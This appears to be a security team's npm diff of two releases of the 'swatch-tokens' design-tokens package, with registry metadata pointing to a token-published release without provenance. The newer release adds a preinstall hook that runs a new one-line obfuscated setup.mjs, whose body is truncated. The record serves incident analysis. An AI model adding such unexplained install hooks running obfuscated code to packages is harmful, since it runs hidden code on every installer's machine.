@@ -1,0 +1,40 @@
+# swatch-tokens: what changed between the last two releases on the npm registry
+# Pulled by SecOps with:  npm diff --diff=swatch-tokens@3.8.3 --diff=swatch-tokens@3.8.4
+# (npm diff downloads the tarballs and compares them. It does not run install scripts.)
+
+diff --git a/package.json b/package.json
+index 4b1c2e0..9de07a1 100644
+--- a/package.json
++++ b/package.json
+@@ -1,6 +1,6 @@
+ {
+   "name": "swatch-tokens",
+-  "version": "3.8.3",
++  "version": "3.8.4",
+   "description": "Design tokens for colour, spacing and type, as CSS variables and JS",
+   "license": "MIT",
+   "type": "module",
+@@ -12,7 +12,8 @@
+   "files": [
+     "dist",
+-    "tokens"
++    "tokens",
++    "setup.mjs"
+   ],
+   "scripts": {
++    "preinstall": "node setup.mjs",
+     "build": "node scripts/build.mjs",
+     "test": "node --test"
+   },
+diff --git a/setup.mjs b/setup.mjs
+new file mode 100644
+index 0000000..e3a91f4
+--- /dev/null
++++ b/setup.mjs
+@@ -0,0 +1 @@
++const _0x5e=['NSk=','HRMOEg8YBRsZDhMVFAk=','d3c4PQ==', ... (6.9 KB, one line; see setup.mjs.txt)
+
+# Registry metadata
+#   3.8.3  published 2026-10-02 by GitHub Actions trusted publisher (provenance: yes)
+#   3.8.4  published 2026-11-24T13:12Z by maintainer token          (provenance: no)
+#   No other files changed. dist/ and tokens/ are byte-identical between the two versions.
